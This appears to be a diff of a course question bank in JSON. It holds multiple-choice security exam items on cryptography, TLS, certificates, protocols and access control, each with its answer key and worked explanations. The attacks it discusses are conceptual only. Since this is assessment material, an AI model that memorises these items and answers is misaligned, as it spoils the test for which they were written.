+  "slides": "L3 lecture3 s.16-18, s.32 (CTR is reading only)",
+  "book": "§6.6 (CTR), §6.9 (reusing IVs)"
  },
  {
-  "id": "asym-023",
-  "subject": "asym",
-  "added": "2026-12-27",
-  "question": "In an online vote, each voter encrypts either the text YES or the text NO with the public RSA key of the election server. Textbook RSA is used, which has no randomness. Eve sees the ciphertext that Alice sends. What can Eve do?",
+  "id": "sym-025",
+  "subject": "sym",
+  "added": "2026-12-28",
+  "question": "An electronic gate opens when it receives the text OPEN, today's date and the correct HMAC tag of the two. To save data, the tag is cut to its first 16 bits. The gate allows an unlimited number of attempts, and an attacker can send 100 a second. The attacker knows the date, but not the key. How safe is the gate?",
   "options": [
-   "Decrypt the vote with the public key, since it reverses what was encrypted with the same key.",
-   "Factor the server's modulus more easily, since the encrypted message is very short.",
-   "Nothing, since only the server has the private key that is needed to read the vote.",
-   "Encrypt YES and NO herself with the public key, and see which result equals Alice's ciphertext."
+   "It can be opened within about 11 minutes, since there are only 65,536 possible tags to try.",
+   "It cannot be opened in practice, since HMAC does not allow the tag to be made shorter.",
+   "It cannot be opened in practice, since the attacker must guess the key, and it is too long.",
+   "It can be opened in about 3 seconds, since a collision is found after 256 attempts."
   ],
-  "answer": 3,
-  "explanation": "Without randomness, the same text always gives the same ciphertext, and everybody can encrypt with the public key. Eve compares the two possibilities. ElGamal avoids this with a new random y for each message, and RSA with random padding such as OAEP.",
-  "details": "In public-key encryption everybody knows the public key. So everybody, including Eve, can encrypt any text. If the encryption is deterministic, the same text always gives the same ciphertext.\n\nEve's attack:\n- She computes c1 = the encryption of YES, and c2 = the encryption of NO.\n- She compares them with Alice's ciphertext.\n- One of them is identical, and Eve knows the vote.\n\nShe has not found the private key and has not broken RSA. She has only guessed the message and checked the guess. This works whenever there are few possible messages.\n\nThe solution is to add randomness. In ElGamal the sender picks a new y for every message and sends (g^y, h^y · m). The same vote then gives a new ciphertext each time, and Eve's own encryption will not match. For RSA, random padding such as OAEP does the same.\n\nWhy the others are wrong:\n- The public key cannot be used to decrypt what was encrypted with it. That requires the private key.\n- It is true that only the server can decrypt, but Eve can guess and compare instead.\n- How hard it is to factor the modulus does not depend on the message.\n\nExam tip: compare with hashing of CPR numbers without a key. The weakness is the same: a deterministic public function and few possible inputs. The textbook says that textbook RSA is not IND-CPA secure for this reason.",
-  "slides": "L4 asym s.16-18",
-  "book": "§11.3-11.4"
+  "answer": 0,
+  "explanation": "The attacker does not need the key, only the right tag. A 16-bit tag has 2^16 = 65,536 possible values, and 65,536 / 100 is about 655 seconds. A longer tag and a limit on attempts solve the problem.",
+  "details": "A MAC can be attacked in two ways without breaking the algorithm: guess the key, or guess the tag. The security is limited by the easier of the two.\n\nCalculate for the gate:\n- The tag has 16 bits, so there are 2^16 = 65,536 possible values, and one of them is correct for today's message.\n- At 100 attempts a second, all of them take 65,536 / 100 = about 655 seconds, or 11 minutes. On average the attacker needs half of that.\n- The gate itself tells the attacker which guess was right, because it opens.\n\nWith a tag of 128 bits there would be 2^128 possibilities, which is hopeless. A limit on the number of attempts also helps a lot.\n\nWhy the others are wrong:\n- 2^8 = 256 is the number for a collision (the birthday bound), where any two messages with the same hash value will do. Here the attacker must hit the tag of one particular message.\n- The length of the key does not help when the tag is easier to guess.\n- A tag may well be shortened. That is common in practice, but one must keep enough bits.\n\nExam tip: decide first what the attacker must find. A collision takes about 2^(n/2) attempts, but one specific value of n bits takes about 2^n.",
+  "slides": "L3 lecture3 s.38-39, s.44-48",
+  "book": "§8.1-8.3, §8.5 (the calculation is our own)"
  },
  {
-  "id": "chan-021",
-  "subject": "chan",
-  "added": "2026-12-27",
-  "question": "A company wants a certificate for its web server shop.example from a certificate authority (CA). What does the CA need from the company?",
+  "id": "sym-026",
+  "subject": "sym",
+  "added": "2026-12-28",
+  "question": "Alice has forgotten her password to a web shop and clicks on 'Forgot password'. A minute later she receives an email with the text: 'Your password is Sommerhus1987'. It is the password that she chose herself two years ago. What does this tell her about the shop?",
   "options": [
-   "The server's private key, since the CA uses it to sign the certificate.",
-   "The server's public key and proof that the company controls the domain shop.example.",
-   "The CA's own root certificate, installed on the server, so that visitors can find it.",
-   "Both of the server's keys, since the CA must check that they belong together."
+   "The shop stores passwords in a form that it can turn back into plaintext, so it does not only store hash values.",
+   "The shop stores a hash value without a salt, since a salt would have made it impossible to compute the password.",
+   "The shop stores nothing about the password, since the email was made from what Alice typed when logging in.",
+   "The shop stores a salted hash value, since it could find the right password among all of its customers."
+  ],
+  "answer": 0,
+  "explanation": "A hash function is one-way, so a shop that stores only hash values cannot send the password. It must have the password in plaintext or encrypted with a key that it has. If the shop is hacked, the attacker may get all the passwords.",
+  "details": "A cryptographic hash function is one-way (pre-image resistant): it is easy to compute H(password), but not possible in practice to go back from the hash value to a good password. This is why passwords should be stored as salted hash values.\n\nA login needs only the hash value. The shop hashes what the user types, together with the salt, and compares the result with the stored value. The shop never needs to know the password again.\n\nWhen the shop can send Alice her old password, it must be stored in a form that can be reversed:\n- in plaintext, or\n- encrypted, with a key that the shop's own system can use. An attacker who takes over the server will often get the key too.\n\nA well-designed shop sends a link that lets Alice choose a new password.\n\nWhy the others are wrong:\n- Without a salt, weak passwords can be guessed quickly with precomputed tables. But a shop does not crack its own hash values to send an email.\n- A salt does not make a hash value reversible. It is only there to make equal passwords look different.\n- Alice could not log in and typed nothing, and the password is two years old.\n\nExam tip: hashing is not encryption. Encryption can be undone with a key, but a hash value cannot be undone at all.",
+  "slides": "L3 lecture3 s.38-43",
+  "book": "§7.1-7.2, §14.6-14.8"
+ },
+ {
+  "id": "asym-024",
+  "subject": "asym",
+  "added": "2026-12-28",
+  "question": "Consider the set of all 4-bit strings with the operation XOR. It is a group, and the neutral element is 0000. What is the inverse of the element 1011?",
+  "options": [
+   "0101, since 1011 + 0101 = 10000 in binary.",
+   "1011, since 1011 XOR 1011 = 0000.",
+   "0000, since 1011 XOR 0000 = 1011.",
+   "0100, since 1011 XOR 0100 = 1111."
   ],
   "answer": 1,
-  "explanation": "The CA signs the pair (name, public key) with its own private key. The server's private key never leaves the company. If the CA had it, the CA could pose as the server.",
-  "details": "A certificate links a public key to a name, and it is signed by a CA. In the notation of the slides it is {B, PKB}skCA: B's name and B's public key, signed with the CA's private key.\n\nHow it is issued:\n- The company creates a key pair on its own server.\n- It sends the public key and the domain name to the CA.\n- The CA checks that the company controls the domain, for example by asking it to put a certain file on the website.\n- The CA signs with its own private key, and the certificate can be given to everybody.\n\nDuring the TLS handshake the server proves that it has the matching private key. Therefore the key must stay secret on the server.\n\nWhy the others are wrong:\n- The CA signs with its own private key. Visitors verify the signature with the CA's public key.\n- It is not necessary to see the private key in order to check that the keys belong together. The company can sign its request with the private key, and the CA verifies this with the public key.\n- The root certificate must be in the visitors' browsers and not come from the server. If it could come from the server, an attacker could bring a root certificate of their own.\n\nExam tip: keep the two key pairs apart, the CA's and the server's. In the quiz from the lecture, the answer is that neither the CA nor the client knows the server's private key.",
-  "slides": "L5 lecture4 s.10-18",
-  "book": "§13.3-13.4, §31.1, §31.3"
+  "explanation": "The inverse is the element that gives the neutral element when it is combined with 1011. A string XORed with itself is always all zeros, so in this group each element is its own inverse.",
+  "details": "A group is a set with an operation that has four properties:\n- Closure: the result is always in the set.\n- Associativity: the placement of brackets does not matter.\n- Neutral element: an element e with a * e = a for all a.\n- Inverse: for each a there is an element b with a * b = e.\n\nHere the operation is XOR on 4-bit strings. XOR gives 0 where the bits are equal and 1 where they differ. So a XOR 0000 = a, and 0000 is the neutral element.\n\nTo find the inverse of 1011, solve 1011 XOR b = 0000. The result is zero in each position only if b has the same bit as 1011 everywhere. So b = 1011.\n\nThis is also why the one-time pad works: XOR with the key a second time removes the key again, since k XOR k = 0.\n\nWhy the others are wrong:\n- 0100 has all bits flipped. The result is 1111, which is not the neutral element.\n- 0101 would be the inverse if the operation were addition modulo 16 (11 + 5 = 16). But the operation is XOR.\n- 0000 is the neutral element. Combining with it changes nothing, and does not lead back to 0000.\n\nExam tip: always find the neutral element first, and then use the given operation and no other. The course exercise does the same with 16-bit strings.",
+  "slides": "L4 asym s.6-7; L3 lecture3 s.16-17",
+  "book": "slides only (groups); §6.2 (XOR); solution in solution-asym-exercises p.1-2"
  },
  {
-  "id": "chan-022",
-  "subject": "chan",
-  "added": "2026-12-27",
-  "question": "It takes 100 ms to send a packet from Alice's browser to a server and get an answer back (one round trip). The browser opens a completely new HTTPS connection. First the TCP handshake is done, then the full TLS handshake. How much time passes, at the least, before the browser can send its first HTTP request?",
+  "id": "asym-025",
+  "subject": "asym",
+  "added": "2026-12-28",
+  "question": "Alice wants to send the same confidential video file of 2 GB to 40 colleagues over the internet. Each colleague has a key pair, and Alice knows all the public keys. Which method keeps the file confidential with the least work and the least data?",
   "options": [
-   "About 200 ms with TLS 1.2, and about 100 ms with TLS 1.3.",
-   "About 300 ms with TLS 1.2, and about 100 ms with TLS 1.3.",
-   "About 200 ms with both, since TLS 1.3 only changes the encryption.",
-   "About 300 ms with TLS 1.2, and about 200 ms with TLS 1.3."
+   "Encrypt the file once with a random symmetric key, and encrypt this key with each of the 40 public keys.",
+   "Encrypt the file with each of the 40 public keys, and send each colleague the version that fits their key.",
+   "Encrypt the file once with Alice's private key, so that all of the colleagues can open it with her public key.",
+   "Encrypt the file once with a random symmetric key, and sign this key before sending it together with the file."
   ],
-  "answer": 3,
-  "explanation": "The TCP handshake takes one round trip before the browser can continue. TLS 1.2 takes two more round trips and TLS 1.3 takes one more. That gives 3 · 100 ms and 2 · 100 ms.",
-  "details": "A round trip (RTT) is the time for a message to the server and an answer back. When the server is far away, the number of round trips decides how long the setup takes.\n\nCount the steps:\n- TCP: the browser sends SYN and gets SYN-ACK back. This is 1 round trip. The final ACK can be sent together with the first TLS message.\n- TLS 1.2: first the two sides agree on ciphers and the server sends its certificate. Then the pre-master secret and the Finished messages are exchanged. This is 2 round trips.\n- TLS 1.3: the browser sends its Diffie-Hellman value already in the first message, so the key is ready after 1 round trip.\n\nThe total is 3 · 100 = 300 ms for TLS 1.2 and 2 · 100 = 200 ms for TLS 1.3.\n\nWhy the others are wrong:\n- 200 ms and 100 ms are the times for TLS alone. TLS runs on top of TCP, so the TCP handshake must be included.\n- 100 ms for TLS 1.3 would require that the browser could send data without a full TLS handshake. This is called 0-RTT, and is only possible when an earlier session is resumed.\n- TLS 1.3 did not only change the encryption to AEAD. It also made the handshake shorter.\n\nExam tip: remember 2 round trips for TLS 1.2, 1 for TLS 1.3 and 0 for resumption in TLS 1.3. These numbers are only on the slides. Read carefully whether TCP is to be included.",
-  "slides": "L5 lecture4 s.41, s.52-57; L2 netsec s.48",
-  "book": "§30.4, §31.1; round trip counts are slides only"
+  "answer": 0,
+  "explanation": "This is hybrid encryption. The large file is encrypted only once with fast symmetric encryption, and only the short key is encrypted 40 times. Each colleague uses their private key to get the symmetric key.",
+  "details": "Public-key encryption solves the problem of key distribution, but it is much slower than symmetric encryption. Hybrid encryption combines the best of both:\n- Alice chooses a random symmetric key k, for example of 128 bits.\n- She encrypts the file once with k: one ciphertext of about 2 GB.\n- She encrypts k with each colleague's public key: 40 short ciphertexts.\n- Each colleague decrypts k with their own private key, and then the file with k.\n\nThe same encrypted file can be used by all 40. Only the 40 short ciphertexts are different.\n\nWhy the others are wrong:\n- Encrypting the whole file with each public key keeps it confidential, but it takes 40 slow encryptions and at least 80 GB of data. With ElGamal, the ciphertext is even twice as long as the message.\n- What can be opened with Alice's public key can be opened by everybody, since the key is public. That gives no confidentiality.\n- A signature shows who has sent the key, but does not hide it. Anyone who sees the message can read k and decrypt the file.\n\nExam tip: note what hybrid encryption does not give. The colleagues do not know that the file comes from Alice, since anyone can use their public keys. For that she must also sign.",
+  "slides": "L4 asym s.13, s.16-19",
+  "book": "§11.1, §11.6 (session keys)"
  },
  {
-  "id": "chan-023",
-  "subject": "chan",
-  "added": "2026-12-27",
-  "question": "A and B know each other's genuine public keys. Na is a new random nonce, and Kab is a new key that B has chosen.\n\n1. A -> B : {A, Na}pkB\n2. B -> A : {Na, Kab}pkA\n\nAssume that nobody can break the encryption, or change an encrypted message without it being noticed. What do A and B know after step 2?",
+  "id": "asym-026",
+  "subject": "asym",
+  "added": "2026-12-28",
+  "question": "A laboratory sends a patient's doctor the result of a test, which is either POSITIVE or NEGATIVE. It encrypts the result with the doctor's public key, using a secure scheme with randomness. It also signs the plaintext result and sends the signature, unencrypted, next to the ciphertext. Eve sees both, and knows the laboratory's public verification key. What can she find out?",
   "options": [
-   "B knows that step 1 came from A, but A does not know whether step 2 came from B.",
-   "Neither knows who it is talking to, since none of the messages has been signed.",
-   "A knows that Kab comes from B, but B does not know whether step 1 came from A.",
-   "Both know who they are talking to, since both of the messages are encrypted."
+   "Nothing about the result, since the encryption has randomness and hides the text completely.",
+   "The result, since she can decrypt the ciphertext with the laboratory's verification key.",
+   "The result, since she can check for which of the two possible texts the signature is valid.",
+   "Nothing about the result, since only the doctor is able to verify the laboratory's signature."
   ],
   "answer": 2,
-  "explanation": "Only B can open step 1 and read Na. When A gets Na back, B must have answered. But anybody can encrypt a message under pkB and write A's name in it, so B has no evidence of who sent step 1.",
-  "details": "To analyse a protocol, ask for each message: who could have made this?\n\nStep 2, seen from A:\n- A has just chosen Na, and has only sent it encrypted under pkB.\n- Only B has skB, so only B could read Na.\n- Step 2 contains Na, so it was made by B, and after step 1. It is not an old message, since Na is new.\n- A can therefore trust that Kab comes from B.\n\nStep 1, seen from B:\n- It is encrypted under pkB, and that key is public.\n- Mallory could have chosen a nonce, written A's name and encrypted it.\n- So B does not know who sent it. But B does know that only A can read Kab, since it is encrypted under pkA.\n\nWhy the others are wrong:\n- Encryption with a public key hides the content. It says nothing about the sender.\n- The statement that only B knows its partner has turned the situation around. The name A in step 1 is only a claim.\n- A signature is one way to authenticate, but not the only one. To return a secret nonce that only one party could read is another.\n\nExam tip: a third step could solve B's problem, if B put a nonce of its own in step 2 and A sent it back. Compare with the slides' example {Kab, B}PKa without a nonce, which anybody can make.",
+  "explanation": "Anyone can verify a signature with the public key. Eve tries POSITIVE and then NEGATIVE, and the signature is valid for only one of them. The encryption is fine, but the signature leaks the message.",
+  "details": "A digital signature gives integrity and authenticity, but no confidentiality. Verification is an algorithm that everybody can run: ver(signature, message, vk) answers true or false.\n\nEve's attack:\n- She guesses the message POSITIVE and runs ver(signature, POSITIVE, vk).\n- If the answer is true, she knows the result. If it is false, the result must be NEGATIVE.\n\nShe needs no secret key, and she does not touch the ciphertext. The attack works because there are so few possible messages that she can try them all.\n\nA solution is to sign first and then encrypt the message and the signature together. Then Eve sees no signature that she can test. The signed text should also contain the patient, the date and the receiver, so that an old result cannot be used again.\n\nWhy the others are wrong:\n- The verification key belongs to the signature scheme. The ciphertext can only be decrypted with the doctor's private key.\n- The randomness does protect the ciphertext, but the leak is in the signature next to it.\n- The verification key is public, so everybody can verify. That is the difference from a MAC, where one needs the secret key.\n\nExam tip: check each part of a message on its own. One part that is sent in the clear can reveal what another part hides.",
+  "slides": "L4 asym s.16, s.19-21",
+  "book": "§12.1 (signatures), §11.1"
+ },
+ {
+  "id": "chan-024",
+  "subject": "chan",
+  "added": "2026-12-28",
+  "question": "A sends B a new key Kab in one step. {...}skA means signed with A's private key, and {...}pkB means encrypted with B's public key:\n\n1. A -> B : {{Kab}skA}pkB\n\nAll public keys are known and genuine. B turns out to be dishonest. What can B do?",
+  "options": [
+   "Find A's private key from the signature, and use it to sign new keys in A's name.",
+   "Nothing, since the message was encrypted for B, and nobody else can therefore be misled by it.",
+   "Change Kab to a key that B chooses, so that A and C afterwards use a key that B has made.",
+   "Encrypt the signed key for C and send it, so that C believes that Kab is a new key shared with A."
+  ],
+  "answer": 3,
+  "explanation": "B can remove the outer encryption and is left with {Kab}skA, which says nothing about whom the key is for. B sends {{Kab}skA}pkC to C. The solution is to put B's name inside the signature.",
+  "details": "Read the message from the inside out:\n- {Kab}skA: A has signed the key. Anyone can see that A made it.\n- {...}pkB: only B can open the outer layer.\n\nWhen B has opened it, B holds {Kab}skA. The signature is valid for everybody, and nothing in it says that Kab was meant for B. B now does this:\n\nB -> C : {{Kab}skA}pkC\n\nC decrypts the message, checks A's signature and finds that it is correct. C believes that Kab is a secret between A and C. But B knows Kab too, and can read what C sends 'to A' or pretend to be A.\n\nThe solution is to sign the names as well: {{A, B, Kab}skA}pkB. Then C sees that the key was meant for B, and rejects it. A timestamp or a nonce is also needed, so that an old message cannot be replayed.\n\nWhy the others are wrong:\n- B cannot change Kab, since A's signature would no longer be valid.\n- A signature does not reveal the private key.\n- The encryption protects against outsiders. It places no limits on what B does with the content.\n\nExam tip: a signature proves who signed the text, and nothing more. Everything that matters, such as the receiver and the time, must be inside the signed text.",
   "slides": "L5 lecture4 s.4-5, s.10-12",
-  "book": "§13.3 (notation), §31.2 (nonces); mostly slides only"
+  "book": "§12.1, §13.1 (background); the attack is our own example"
  },
  {
-  "id": "aac-021",
-  "subject": "aac",
-  "added": "2026-12-27",
-  "question": "Bob logs in to his electricity company's website with a password and a code from an app. His bill is at /invoice?id=5012. He changes the number to 5013 and sees his neighbour's bill. What is missing on the website?",
+  "id": "chan-025",
+  "subject": "chan",
+  "added": "2026-12-28",
+  "question": "Alice reads her bank's website over TLS. Mallory controls the network and changes a few bits in one of the encrypted TLS records from the bank. She also corrects the TCP checksum. What happens?",
   "options": [
-   "Authentication: the server cannot know whether it is Bob or the neighbour who is logged in.",
-   "Auditing: with a log of all requests, the neighbour's bill would not have been shown.",
-   "Encryption: with HTTPS, Bob would not have been able to see or change the number.",
-   "Access control: the server knows who Bob is, but does not check if he may read this bill."
+   "Alice's browser asks the bank to send the record again, and the page is then shown as normal.",
+   "Alice's browser discovers the change, sends a warning alert and shows the rest of the page.",
+   "Alice's browser discovers the change, sends a fatal alert and ends the connection.",
+   "Alice's browser shows a page with a few wrong characters, since the record can still be decrypted."
+  ],
+  "answer": 2,
+  "explanation": "The integrity check of the record fails, since Mallory does not know the key. The alert bad_record_mac is fatal, so the connection ends at once. Mallory can disturb the connection, but not change what Alice sees.",
+  "details": "The TLS record protocol protects each piece of data in two ways: encryption for confidentiality and a MAC for integrity. TLS 1.3 does both in one step with AEAD.\n\nWhat happens to the changed record:\n- TCP accepts the packet, since the TCP checksum fits. It has no key and does not stop an attacker.\n- The TLS software checks the integrity of the record. Mallory has no key and cannot make the check succeed.\n- The receiver throws the data away and sends the alert bad_record_mac. This is a fatal alert, and the connection is terminated immediately.\n\nSo Mallory achieves a denial of service, which TLS cannot prevent. She could just as well have blocked the packets.\n\nWhy the others are wrong:\n- Warning alerts exist, and the session may continue after them. But a failed integrity check is on the slide's list of fatal alerts.\n- With encryption alone, such as AES-CTR without a MAC, Alice would see wrong characters. The integrity check is there to avoid exactly that.\n- TCP sends lost packets again, but here TCP has delivered the packet without errors. TLS does not ask for a record again.\n\nExam tip: keep the three goals apart. TLS gives confidentiality and integrity against an attacker on the network, but not availability.",
+  "slides": "L5 lecture4 s.43-44, s.48",
+  "book": "§31.1; §8.7-8.8; the alert protocol is slides only"
+ },
+ {
+  "id": "chan-026",
+  "subject": "chan",
+  "added": "2026-12-28",
+  "question": "A company changes from certificates that are valid for three years to certificates that are valid for 90 days and are renewed automatically. Which security advantage does this give?",
+  "options": [
+   "The certificate can no longer be issued to a phishing site, since the CA checks the company behind it each time that it is renewed.",
+   "The signature of the CA becomes harder to forge, since an attacker has only 90 days to find the private key of the CA.",
+   "The certificate no longer has to be signed by a CA, since browsers trust certificates that are valid for less than 100 days.",
+   "If the server's private key is stolen, it can only be misused for a short time, even if browsers do not check for revocation."
   ],
   "answer": 3,
-  "explanation": "Authentication is about who you are, and access control is about what you may do. Bob's login worked well. But the server returned the bill without checking whether it belongs to him.",
-  "details": "Three things are easy to confuse:\n- Authentication verifies who the user is.\n- Access control (authorisation) decides what this user may do with a certain resource.\n- Auditing records what has happened.\n\nIn the figure in the lecture, the user first goes through the authentication function, and then through the access control function for each resource.\n\nIn the scenario:\n- Bob has logged in with two factors. The server knows that it is Bob.\n- He asks for invoice 5013. The server should check: is Bob the owner of 5013?\n- The server does not do this, and simply returns the bill.\n\nThis also violates complete mediation, which says that every access must be checked. It does not help to show Bob only links to his own bills, since he can write the address himself.\n\nWhy the others are wrong:\n- There is no doubt about who is logged in. An even stronger login would not change anything.\n- HTTPS protects the traffic from others on the network. Bob is at one end of the connection himself, and can send whatever he wants.\n- A log can reveal the problem afterwards. It does not prevent the access.\n\nExam tip: if the right person is logged in but can do too much, it is an access control problem. If the wrong person can log in, it is an authentication problem. Hard-to-guess numbers would make it more difficult, but would not replace the check.",
-  "slides": "L7 aac24 s.4-6, s.26-27; L1 intro26 s.52",
-  "book": "§1.8; Stallings §4.1 (ac.md p.3)"
+  "explanation": "An expired certificate is rejected by the browser itself, without asking anyone. A short validity period therefore limits the damage when revocation does not work. The price is that the certificate has to be renewed often.",
+  "details": "A certificate binds a public key to a name. If the private key is stolen, the attacker can pretend to be the server for as long as the certificate is accepted. There are two ways to stop this:\n- Revocation: the CA announces that the certificate is no longer valid, by CRL or OCSP. This only works if the browser gets the message, and an attacker who controls the network may block it.\n- Expiry: the certificate has an end date. The browser checks it alone, with its own clock.\n\nWith a validity of three years, a stolen key can be useful for up to three years if revocation fails. With 90 days, it is 90 days at most. The company must also choose a new key when it renews, or else the stolen key fits the new certificate too.\n\nThe price is more work and more dependence on the CA. This is why the renewal should be automatic.\n\nWhy the others are wrong:\n- Automatic renewal normally means domain validation, which checks control of the domain and not the company. A phishing site can get such a certificate for its own domain.\n- The CA uses the same key for many years, so the validity of one certificate does not change how hard that key is to break.\n- All certificates in this system must be signed by a CA that the browser trusts.\n\nExam tip: expiry limits the damage, while revocation stops it at once, if it works.",
+  "slides": "L5 lecture4 s.13-14, s.18-19, s.26-29",
+  "book": "§13.6 (validity periods and revocation lists)"
  },
  {
-  "id": "aac-022",
+  "id": "aac-024",
   "subject": "aac",
-  "added": "2026-12-27",
-  "question": "Anna has the clearance Secret. She downloads a game that contains hidden code. When she runs it, it runs as Anna and at her level Secret. The code reads her Secret file plans.txt and tries to write a copy to an Unclassified file that Mallory can read. Anna has permission to write to that file. What happens?",
+  "added": "2026-12-28",
+  "question": "An attacker has two million email addresses with passwords that were leaked from a gaming forum. The attacker tries each pair once on a web shop and gets into 9,000 accounts. The shop has never been hacked. It stores passwords as salted hash values and locks an account after five wrong attempts. What would have protected these 9,000 customers best?",
   "options": [
-   "Bell-LaPadula stops the reading, since the game itself has not been given any clearance.",
-   "Ordinary discretionary access control allows both steps, but Bell-LaPadula stops the writing.",
-   "Ordinary discretionary access control stops the writing, since Anna did not approve it herself.",
-   "Bell-LaPadula allows both steps, since Anna's clearance is at least as high as both files."
+   "A different password for each site, for example from a password wallet, or a second factor in the shop.",
+   "A lower limit in the shop, so that an account is locked after three wrong attempts instead of five.",
+   "A slower hash function in the shop, so that the stored passwords take longer to guess for the attacker.",
+   "Longer passwords, so that the customers' passwords cannot be guessed by trying all possibilities."
+  ],
+  "answer": 0,
+  "explanation": "The customers had used the same password on the forum and in the shop, so the attacker already had the right password. Nothing had to be guessed. Unique passwords or a second factor make a leaked password useless elsewhere.",
+  "details": "This attack is often called credential stuffing. It uses the fact that people reuse passwords: a leak from one site opens accounts on other sites.\n\nWhy the shop's protection did not help:\n- Salted hash values protect the passwords if the shop's own database is stolen. The passwords came from the forum.\n- The limit on attempts stops guessing. Here the attacker makes only one attempt per account, and for 9,000 of them it is right.\n\nWhat does help:\n- A password wallet (password manager) can create and remember a different password for each site. A leak from the forum then says nothing about the shop.\n- With a second factor, the attacker also needs, for example, the customer's phone.\n\nWhy the others are wrong:\n- A slower hash function makes each guess against a stolen database more expensive. No hash values were attacked in the shop.\n- A limit of three is no better than five, since one attempt was enough.\n- A long password that is reused leaks just as completely as a short one, if the forum did not store it safely.\n\nCompare with trying one common password on many accounts: there the attacker guesses. Here the attacker knows.\n\nExam tip: ask where the attacker got the password from. The right defence depends on that.",
+  "slides": "L7 aac24 s.12-16, s.24",
+  "book": "§14.1 (password reuse, server compromise), §14.3"
+ },
+ {
+  "id": "aac-025",
+  "subject": "aac",
+  "added": "2026-12-28",
+  "question": "On a Linux server, ls -l shows this for the shared directory /shared and for a file in it:\n\ndrwxrwxrwt  2 root   root   4096  /shared\n-rw-r--r--  1 alice  staff  1200  /shared/plan.txt\n\nBob is an ordinary user and is not a member of the group staff. What can Bob do?",
+  "options": [
+   "Read plan.txt and delete it, since everybody has write permission to the directory /shared.",
+   "Read and change plan.txt, since the permissions of the directory also apply to its files.",
+   "Read plan.txt, but not create his own files in /shared, since the directory is owned by root.",
+   "Read plan.txt and create his own files in /shared, but not change or delete plan.txt."
+  ],
+  "answer": 3,
+  "explanation": "The last letter of the directory's permissions is t, the sticky bit. In such a directory everybody may create files, but only the owner of a file (or the superuser) may delete or rename it.",
+  "details": "Read the permissions in groups of three: owner, group and others.\n\nThe directory /shared has rwx for all, so everybody may list it, enter it and create files in it. The t at the end takes the place of the last x. It means that others have x and that the sticky bit is set.\n\nThe file plan.txt has rw- for alice, r-- for the group staff and r-- for others. Bob belongs to 'others', so he may read the file but not write to it.\n\nWhat about deleting it? Deleting a file changes the directory and not the file. Without the sticky bit, write permission to the directory would be enough, and Bob could delete Alice's file. The sticky bit adds a rule: only the owner can delete, rename or move a file. (The owner of the directory and root can do it too.)\n\nWhy the others are wrong:\n- The argument about write permission to the directory is correct for a directory without the sticky bit. Here the t changes the result.\n- The permissions of a directory control its list of files. The content of a file is controlled by the file's own permissions.\n- That root owns the directory does not matter here, since others also have w and x.\n\nExam tip: /tmp is the classic example, with mode 1777. Compare with the exercise about a directory with mode 730, where there is no sticky bit.",
+  "slides": "L7 aac24 s.32-34",
+  "book": "slides and Stallings §4.4 (ac p.13-15)"
+ },
+ {
+  "id": "aac-026",
+  "subject": "aac",
+  "added": "2026-12-28",
+  "question": "A company wants the access to its documents to depend on an employee's department (8 possible), type of employment (3 possible) and country (5 possible). Every combination may need different permissions. The company compares role-based (RBAC) and attribute-based (ABAC) access control. What is the best assessment?",
+  "options": [
+   "RBAC needs only 3 roles, one for each property, while ABAC needs 120 different rules.",
+   "RBAC may need 120 roles, while ABAC can use the three properties directly in its rules.",
+   "RBAC needs 16 roles, one for each possible value, so the two models take equally much work.",
+   "RBAC may need 120 roles, but ABAC cannot be used, since it only looks at the documents."
   ],
   "answer": 1,
-  "explanation": "With discretionary access control (DAC), a program has the same rights as the user who runs it. Bell-LaPadula has the rule 'no write down': a subject at level Secret cannot write to an Unclassified file, no matter who asks.",
-  "details": "A program with a hidden harmful function is called a Trojan horse. The question shows why Bell-LaPadula does not only have a rule for reading, but also one for writing.\n\nWith discretionary access control (DAC), the owner decides who has access, and a program runs with the rights of its user:\n- Read plans.txt: Anna may, so the game may.\n- Write to the Unclassified file: Anna may, so the game may.\nThe system cannot see that Anna did not want this.\n\nWith Bell-LaPadula, the levels are checked as well:\n- No read up: reading requires class(file) ≤ class(subject). Secret ≤ Secret, so reading is allowed.\n- No write down: writing requires class(subject) ≤ class(file). Secret ≤ Unclassified is false, so writing is denied.\nThe secret cannot flow down to Mallory.\n\nWhy the others are wrong:\n- DAC does not know the difference between what Anna does and what her programs do.\n- The game runs at Anna's level, as the question says. The reading is therefore allowed.\n- A high clearance is enough for reading down, but not for writing down. This is the most common mistake about the model.\n\nExam tip: 'no write down' is not there because we distrust Anna, but because we cannot trust all the programs that she runs. Remember that Bell-LaPadula protects confidentiality only. The game could still have ruined files at the level Secret or above.",
-  "slides": "L7 aac24 s.31-34, s.39-40",
-  "book": "slides only (Bell-LaPadula); Stallings §4.1, §4.3 (DAC)"
+  "explanation": "If each combination needs its own permissions, there must be a role for each: 8 x 3 x 5 = 120. This is called role explosion. ABAC evaluates a rule with the employee's attributes when access is requested.",
+  "details": "In role-based access control (RBAC), permissions are given to roles, and users are given roles. It works well when there are a few clear job functions. In attribute-based access control (ABAC), a rule looks at properties (attributes) of the user, the object and the environment.\n\nCount the roles: a role must stand for one combination of department, employment and country. There are 8 x 3 x 5 = 120 combinations. Add a fourth property with two values, and there are 240. Stallings shows that the number of roles is the product of the possible values, so it grows exponentially with the number of attributes.\n\nWith ABAC, the company can write for example: access is allowed if Department(user) = Department(document) and Country(user) = Country(document). One rule then covers many combinations. If an employee moves to another country, only the attribute is changed.\n\nWhy the others are wrong:\n- 8 + 3 + 5 = 16 counts the values, but not the combinations. One role for each value cannot express permissions that depend on a combination.\n- A property is not a role. Three roles cannot tell the 120 groups apart.\n- ABAC looks at the user, the object and the environment, and not only at the documents.\n\nExam tip: ABAC is more flexible, but not free. The rules must be evaluated for each request, and it can be harder to see who has access to what.",
+  "slides": "L7 aac24 s.31, s.43-45",
+  "book": "slides and Stallings §4.6 (ac p.27-28)"
  },
  {
-  "id": "aac-023",
-  "subject": "aac",
-  "added": "2026-12-27",
-  "question": "A cloud service lets Alice create a link with a long random code for one of her documents. Everybody who has the link can read the document without logging in. The service keeps no record of who has received the link. Which description of this solution is correct?",
-  "options": [
-   "It works like mandatory access control: Alice cannot decide who can read the document.",
-   "It works like a capability: possession gives access, and it is hard to know who has it.",
-   "It works like an access control list: the service checks the reader's name in a list.",
-   "It works like role-based access control: all of the readers share the role of guest."
-  ],
-  "answer": 1,
-  "explanation": "A capability is a ticket that gives its holder certain rights to an object. The link is such a ticket: it can be passed on, and must be impossible to guess. An access control list would instead be stored with the document and contain the names of the readers.",
